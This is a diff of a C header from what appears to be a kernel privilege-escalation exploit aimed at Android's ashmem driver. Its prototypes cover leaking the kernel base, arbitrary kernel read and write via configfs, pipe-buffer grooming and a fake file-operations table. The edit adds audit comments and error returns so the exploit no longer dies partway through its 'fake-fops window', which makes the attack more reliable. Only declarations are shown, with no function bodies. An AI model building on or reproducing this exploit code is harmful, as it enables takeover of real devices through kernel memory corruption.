@@ -420,13 +420,21 @@ void slide_pselect_put_waiter_word(fd_set *in, fd_set *out, fd_set *ex,
                                   uint64_t value, const char *name);
 void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex);
 void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd);
-void slide_pselect_stack_copy(void);
+/* AUDIT A-20 (round 25): returns 0 on success, -1 if the pselect fd-set/pipe
+ * scaffolding could not be built. Runs in the forked slide child's waiter
+ * thread; a non-fatal return lets the child report instead of dying in a
+ * pr_error() with the PI choreography half-done. */
+int slide_pselect_stack_copy(void);
 int hex_value(char c);
 uint64_t slide_read_stext(void);
 uint64_t slide_child_leak_stext(void);
 int slide_leak_kernel_base(void);
 int clone_memfd(void);
-void prepare_ctxs(void);
+/* AUDIT P-11 (round 6, 2026-12-12): returns 0 on success, -1 if a calloc fails.
+ * It used to pr_error() + _exit(1), which is fatal because prepare_kernel_page()
+ * is reachable from the retry path inside the fake-fops window. On failure the
+ * ctx pointers are left NULL/mm_cnt 0 so the shared cleanup path stays safe. */
+int prepare_ctxs(void);
 
 ssize_t configfs_write_once(int fd, uintptr_t target, const void *data, size_t len);
 ssize_t configfs_read_once(int fd, uintptr_t target, void *data, size_t len);
@@ -513,7 +521,11 @@ int apply_kimage_base(uint64_t text_base);
  * exploit-backup-20260819 for the old code. */
 
 void resize_pipe_slots(int pipefd[2], size_t slots);
-void make_pipe_object(int pipefd[2]);
+/* AUDIT P-9 (round 6, 2026-12-12): returns 0 on success, -1 if pipe() failed.
+ * It used SYSCHK(pipe()), i.e. exit(-1), from prepare_pipe_buffer_page() — which
+ * runs while *ashmem_misc.fops is the fake table. On failure both pipefd slots
+ * are set to -1 so a later close pass cannot touch a stale fd. */
+int make_pipe_object(int pipefd[2]);
 void alloc_pipe_object(int pipefd[2]);
 void free_pipe_object(int pipefd[2]);
 void reset_pipe_attempt(void);
